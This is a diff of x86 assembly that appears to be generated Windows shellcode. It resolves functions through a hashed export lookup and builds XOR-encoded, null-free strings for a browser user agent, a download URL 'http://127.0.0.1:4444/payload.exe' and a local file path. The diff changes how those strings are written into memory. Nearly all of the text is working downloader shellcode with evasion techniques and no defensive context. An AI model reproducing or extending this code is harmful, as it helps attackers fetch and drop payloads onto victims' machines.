@@ -129,6 +129,7 @@ inc_next:
     mov  eax, [ebp-0x14]
     cmp ecx, eax
     jl find_export_loop
+    int3                        ; hash not found
 ; -- Main --
 
 ; __ALIGNMENT_NOPS__
@@ -231,41 +232,56 @@ main:
 
 ; -- String Construction --
 
-; --- user_agent: "Mozilla/5.0" (push) ---
-; emit_push: "Mozilla/5.0" (null-safe)
-; ESP = pointer to "Mozilla/5.0\0" after pushes
+; --- user_agent: "Mozilla/5.0" (mov) ---
+    lea  edi, [ebp-0x10c]
+; emit_mov: "Mozilla/5.0" (null-safe)
+; 12 bytes written to [edi]
 
-    push 0x01312f34
-    xor  dword ptr [esp], 0x01010101
-    push 0x2f616c6c
-    push 0x697a6f4d
-    mov  esi, esp        ; ESI = "Mozilla/5.0"
+    mov  eax, 0x697a6f4d
+    mov  [edi], eax
+    mov  eax, 0x2f616c6c
+    mov  [edi+0x4], eax
+    mov  eax, 0x01312f34
+    xor  eax, 0x01010101  ; decode -> 0x00302e35
+    mov  [edi+0x8], eax
 
-; --- url: "http://127.0.0.1:4444/payload.exe" (push) ---
-; emit_push: "http://127.0.0.1:4444/payload.exe" (null-safe)
-; ESP = pointer to "http://127.0.0.1:4444/payload.exe\0" after pushes
+; --- url: "http://127.0.0.1:4444/payload.exe" (mov) ---
+    lea  edi, [ebp-0x130]
+; emit_mov: "http://127.0.0.1:4444/payload.exe" (null-safe)
+; 36 bytes written to [edi]
 
-    push 0x01010164
-    xor  dword ptr [esp], 0x01010101
-    push 0x78652e64
-    push 0x616f6c79
-    push 0x61702f34
-    push 0x3434343a
-    push 0x312e302e
-    push 0x302e3732
-    push 0x312f2f3a
-    push 0x70747468
-    mov  esi, esp        ; ESI = "http://127.0.0.1:4444/payload.exe"
+    mov  eax, 0x70747468
+    mov  [edi], eax
+    mov  eax, 0x312f2f3a
+    mov  [edi+0x4], eax
+    mov  eax, 0x302e3732
+    mov  [edi+0x8], eax
+    mov  eax, 0x312e302e
+    mov  [edi+0xc], eax
+    mov  eax, 0x3434343a
+    mov  [edi+0x10], eax
+    mov  eax, 0x61702f34
+    mov  [edi+0x14], eax
+    mov  eax, 0x616f6c79
+    mov  [edi+0x18], eax
+    mov  eax, 0x78652e64
+    mov  [edi+0x1c], eax
+    mov  eax, 0x01010164
+    xor  eax, 0x01010101  ; decode -> 0x00000065
+    mov  [edi+0x20], eax
 
-; --- dst_path: "C:\dest.txt" (push) ---
-; emit_push: "C:\dest.txt" (null-safe)
-; ESP = pointer to "C:\dest.txt\0" after pushes
+; --- dst_path: "C:\dest.txt" (mov) ---
+    lea  edi, [ebp-0x13c]
+; emit_mov: "C:\dest.txt" (null-safe)
+; 12 bytes written to [edi]
 
-    push 0x01757975
-    xor  dword ptr [esp], 0x01010101
-    push 0x2e747365
-    push 0x645c3a43
-    mov  esi, esp        ; ESI = "C:\dest.txt"
+    mov  eax, 0x645c3a43
+    mov  [edi], eax
+    mov  eax, 0x2e747365
+    mov  [edi+0x4], eax
+    mov  eax, 0x01757975
+    xor  eax, 0x01010101  ; decode -> 0x00747874
+    mov  [edi+0x8], eax
 
 ; -- Structure Initialization --
 
